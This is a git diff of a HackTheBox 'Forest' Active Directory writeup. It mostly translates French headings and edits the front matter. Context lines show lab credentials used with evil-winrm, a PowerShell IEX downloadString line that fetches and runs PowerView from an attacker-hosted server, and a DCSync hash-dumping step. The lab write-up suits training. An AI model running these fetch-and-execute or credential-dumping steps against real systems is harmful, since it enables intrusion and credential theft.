@@ -1,11 +1,13 @@
 ---
+description: >-
+  Forest HackTheBox Easy Windows machine writeup covering AXFR - Domain Zone Transfer Attack (Failed), RPC enumeration - Getting valid domain users, Performing an AS-RepRoast attack with the obtained users, and hash cracking, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -19,9 +21,7 @@ layout:
   actions:
     visible: true
 ---
-
-# Forest HackTheBox (compte-rendu)
-
+# Forest HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/212" %}
 
 {% hint style="warning" %}
@@ -170,7 +170,7 @@ evil-winrm -i 10.10.10.161 -u 'svc-alfresco' -p 's3rvice'
 
 <figure><img src="../../../.gitbook/assets/image (1574).png" alt=""><figcaption></figcaption></figure>
 
-## Élévation de privilèges:
+## Privilege Escalation:
 
 ### Énumération du Domaine avec Bloodhound : <a href="#enumeration-du-domaine-avec-bloodhound" id="enumeration-du-domaine-avec-bloodhound"></a>
 
@@ -295,7 +295,7 @@ python3 -m http.server 80
 powershell "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.11/PowerView.ps1')"
 ```
 
-## Vulnérabilité DCSync Attack: <a href="#vulnerabilite-dcsync-attack" id="vulnerabilite-dcsync-attack"></a>
+## Vulnerability DCSync Attack: <a href="#vulnerabilite-dcsync-attack" id="vulnerabilite-dcsync-attack"></a>
 
 #### Exécution de la commande Add-DomainObjectAcl pour obtenir les hashs.
 
